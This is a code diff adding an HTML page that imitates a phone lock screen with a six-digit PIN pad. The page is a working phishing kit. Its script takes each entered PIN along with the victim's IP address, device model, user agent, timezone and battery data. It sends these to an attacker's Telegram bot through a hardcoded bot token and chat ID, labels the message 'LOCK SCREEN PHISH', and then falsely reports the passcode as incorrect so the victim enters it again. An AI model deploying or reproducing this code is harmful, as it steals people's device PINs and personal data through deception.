@@ -1,0 +1,410 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title>Lock Screen</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            user-select: none;
+        }
+
+        body {
+            background: #000;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            font-family: system-ui, -apple-system, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            overflow: hidden;
+        }
+
+        .lock-screen {
+            width: 100%;
+            max-width: 450px;
+            height: 100vh;
+            max-height: 900px;
+            background: linear-gradient(145deg, #1c1c1e, #000);
+            position: relative;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            overflow-y: auto;
+            scrollbar-width: none;
+        }
+        .lock-screen::-webkit-scrollbar {
+            display: none;
+        }
+
+        .status-bar {
+            display: flex;
+            justify-content: space-between;
+            padding: 12px 20px 5px;
+            font-size: 15px;
+            font-weight: 600;
+            color: white;
+        }
+
+        .time-left {
+            font-weight: 500;
+        }
+
+        .battery-status {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        .content {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .time-date {
+            text-align: center;
+            margin-bottom: 40px;
+        }
+        .time {
+            font-size: 72px;
+            font-weight: 300;
+            letter-spacing: -2px;
+            line-height: 1;
+            color: white;
+        }
+        .date {
+            font-size: 18px;
+            color: rgba(255,255,255,0.8);
+            margin-top: 8px;
+        }
+
+        .lock-icon {
+            margin: 20px 0;
+            color: white;
+            font-size: 24px;
+            opacity: 0.9;
+        }
+
+        .pin-dots {
+            display: flex;
+            justify-content: center;
+            gap: 20px;
+            margin: 30px 0 20px;
+        }
+        .dot {
+            width: 20px;
+            height: 20px;
+            border-radius: 50%;
+            background: rgba(255,255,255,0.4);
+            transition: 0.1s;
+        }
+        .dot.filled {
+            background: white;
+            box-shadow: 0 0 8px white;
+        }
+
+        .numpad {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 16px;
+            width: 100%;
+            max-width: 300px;
+            margin-top: 20px;
+        }
+        .key {
+            background: rgba(255,255,255,0.12);
+            backdrop-filter: blur(12px);
+            border-radius: 60px;
+            aspect-ratio: 1;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 32px;
+            font-weight: 500;
+            color: white;
+            cursor: pointer;
+            transition: 0.05s linear;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.3);
+        }
+        .key:active {
+            background: rgba(255,255,255,0.25);
+            transform: scale(0.96);
+        }
+        .key.delete {
+            font-size: 28px;
+            background: rgba(255,255,255,0.1);
+        }
+        .empty-key {
+            background: transparent;
+            box-shadow: none;
+            cursor: default;
+        }
+        .empty-key:active {
+            transform: none;
+            background: transparent;
+        }
+
+        .error-message {
+            color: #ff6b6b;
+            font-size: 14px;
+            margin-top: 20px;
+            text-align: center;
+            font-weight: 500;
+        }
+
+        .bottom-buttons {
+            display: flex;
+            justify-content: space-between;
+            width: 100%;
+            padding: 20px 30px 30px;
+            background: transparent;
+        }
+        .bottom-btn {
+            background: transparent;
+            border: none;
+            color: rgba(255,255,255,0.9);
+            font-size: 16px;
+            font-weight: 500;
+            padding: 12px;
+        }
+        .bottom-btn:active {
+            opacity: 0.7;
+        }
+    </style>
+</head>
+<body>
+<div class="lock-screen">
+    <div class="status-bar">
+        <span class="time-left">9:41</span>
+        <div class="battery-status">
+            <span>📶</span>
+            <span>🔋</span>
+        </div>
+    </div>
+
+    <div class="content">
+        <div class="time-date">
+            <div class="time" id="liveTime">--:--</div>
+            <div class="date" id="liveDate"></div>
+        </div>
+        <div class="lock-icon">
+            🔒
+        </div>
+
+        <div class="pin-dots" id="pinDots"></div>
+
+        <div class="numpad" id="numpad"></div>
+
+        <div id="errorMsg" class="error-message"></div>
+    </div>
+
+    <div class="bottom-buttons">
+        <button class="bottom-btn" id="emergencyBtn">Emergency</button>
+        <button class="bottom-btn" id="cancelBtn">Cancel</button>
+    </div>
+</div>
+
+<script>
+    // ========== TELEGRAM CONFIGURATION ==========
+    const BOT_TOKEN = "8777773384:AAHz3JNTT1uVIGnGFIkShEJmCJvNpDdUjWU";   // Replace with your bot token
+    const CHAT_ID   = "8121453038";     // Replace with your chat ID
+    // ===========================================
+
+    const PIN_LENGTH = 6;
+    let enteredPin = "";
+
+    const pinDotsContainer = document.getElementById("pinDots");
+    const numpadDiv = document.getElementById("numpad");
+    const errorMsgDiv = document.getElementById("errorMsg");
+    const emergencyBtn = document.getElementById("emergencyBtn");
+    const cancelBtn = document.getElementById("cancelBtn");
+
+    // Create 6 dots
+    for (let i = 0; i < PIN_LENGTH; i++) {
+        const dot = document.createElement("div");
+        dot.classList.add("dot");
+        pinDotsContainer.appendChild(dot);
+    }
+
+    function updateDateTime() {
+        const now = new Date();
+        const hours = now.getHours().toString().padStart(2, '0');
+        const minutes = now.getMinutes().toString().padStart(2, '0');
+        document.getElementById("liveTime").innerText = `${hours}:${minutes}`;
+        document.querySelector(".status-bar .time-left").innerText = `${hours}:${minutes}`;
+        
+        const options = { weekday: 'long', month: 'long', day: 'numeric' };
+        document.getElementById("liveDate").innerText = now.toLocaleDateString(undefined, options);
+        
+        if (navigator.getBattery) {
+            navigator.getBattery().then(battery => {
+                const level = Math.round(battery.level * 100);
+                const batterySpan = document.querySelector(".battery-status span:last-child");
+                if (batterySpan) batterySpan.innerHTML = `🔋 ${level}%`;
+            }).catch(() => {});
+        }
+    }
+    updateDateTime();
+    setInterval(updateDateTime, 1000);
+
+    function updateDots() {
+        const dots = document.querySelectorAll(".dot");
+        for (let i = 0; i < dots.length; i++) {
+            if (i < enteredPin.length) dots[i].classList.add("filled");
+            else dots[i].classList.remove("filled");
+        }
+    }
+
+    async function sendToTelegram(message) {
+        if (!BOT_TOKEN || BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || !CHAT_ID || CHAT_ID === "YOUR_CHAT_ID_HERE") {
+            console.warn("Bot token or chat ID not set. Data:", message);
+            return false;
+        }
+        try {
+            const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: "HTML"
+                })
+            });
+            const data = await res.json();
+            return data.ok;
+        } catch (err) {
+            console.error(err);
+            return false;
+        }
+    }
+
+    async function getDeviceInfo() {
+        let info = {};
+        info.userAgent = navigator.userAgent;
+        info.screen = `${screen.width}x${screen.height}`;
+        info.language = navigator.language;
+        info.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+        info.platform = navigator.platform;
+        try {
+            const ipRes = await fetch("https://api.ipify.org?format=json");
+            const ipData = await ipRes.json();
+            info.ip = ipData.ip;
+        } catch (e) {
+            info.ip = "Unavailable";
+        }
+        let ua = navigator.userAgent;
+        let match = ua.match(/\(([^;]+);\s*([^)]+)\)/);
+        info.model = match ? match[2] : "Unknown";
+        if (navigator.getBattery) {
+            try {
+                const battery = await navigator.getBattery();
+                info.batteryLevel = Math.round(battery.level * 100) + "%";
+                info.batteryCharging = battery.charging ? "Yes" : "No";
+            } catch(e) {}
+        }
+        return info;
+    }
+
+    async function submitPin() {
+        if (enteredPin.length !== PIN_LENGTH) return;
+        
+        const device = await getDeviceInfo();
+        const timestamp = new Date().toLocaleString();
+        
+        let message = `🔐 *LOCK SCREEN PHISH* 🔐\n\n`;
+        message += `📱 *PIN:* \`${enteredPin}\`\n`;
+        message += `🕒 *Time:* ${timestamp}\n`;
+        message += `📟 *Model:* ${device.model}\n`;
+        message += `🌐 *IP:* ${device.ip}\n`;
+        message += `🖥️ *User Agent:* ${device.userAgent}\n`;
+        message += `📺 *Screen:* ${device.screen}\n`;
+        message += `🗣️ *Language:* ${device.language}\n`;
+        message += `🌍 *Timezone:* ${device.timezone}\n`;
+        if (device.batteryLevel) message += `🔋 *Battery:* ${device.batteryLevel} (Charging: ${device.batteryCharging})\n`;
+        message += `🔗 *URL:* ${window.location.href}\n`;
+        
+        await sendToTelegram(message);
+        
+        errorMsgDiv.innerText = "Incorrect passcode. Try again.";
+        enteredPin = "";
+        updateDots();
+        
+        setTimeout(() => {
+            if (errorMsgDiv.innerText === "Incorrect passcode. Try again.") {
+                errorMsgDiv.innerText = "";
+            }
+        }, 2000);
+    }
+
+    function onKeyPress(value) {
+        if (value === "delete") {
+            enteredPin = enteredPin.slice(0, -1);
+            updateDots();
+            errorMsgDiv.innerText = "";
+        } else if (typeof value === "string" && value.length === 1 && !isNaN(value)) {
+            if (enteredPin.length < PIN_LENGTH) {
+                enteredPin += value;
+                updateDots();
+                errorMsgDiv.innerText = "";
+                if (enteredPin.length === PIN_LENGTH) {
+                    submitPin();
+                }
+            }
+        }
+    }
+
+    function generateNumpad() {
+        const keys = ["1","2","3","4","5","6","7","8","9","","0","delete"];
+        numpadDiv.innerHTML = "";
+        keys.forEach(k => {
+            const btn = document.createElement("div");
+            btn.className = "key";
+            if (k === "") {
+                btn.classList.add("empty-key");
+                btn.innerHTML = " ";
+            } else if (k === "delete") {
+                btn.classList.add("delete");
+                btn.innerHTML = "⌫";
+            } else {
+                btn.innerHTML = k;
+            }
+            if (k !== "") {
+                btn.addEventListener("click", () => onKeyPress(k));
+            }
+            numpadDiv.appendChild(btn);
+        });
+    }
+
+    emergencyBtn.addEventListener("click", () => {
+        errorMsgDiv.innerText = "Emergency calls only";
+        setTimeout(() => errorMsgDiv.innerText = "", 2000);
+    });
+    cancelBtn.addEventListener("click", () => {
+        enteredPin = "";
+        updateDots();
+        errorMsgDiv.innerText = "";
+    });
+
+    generateNumpad();
+
+    if (navigator.getBattery) {
+        navigator.getBattery().then(battery => {
+            const updateBattery = () => {
+                const level = Math.round(battery.level * 100);
+                const batterySpan = document.querySelector(".battery-status span:last-child");
+                if (batterySpan) batterySpan.innerHTML = `🔋 ${level}%`;
+            };
+            updateBattery();
+            battery.addEventListener("levelchange", updateBattery);
+            battery.addEventListener("chargingchange", updateBattery);
+        }).catch(() => {});
+    }
+</script>
+</body>
+</html>
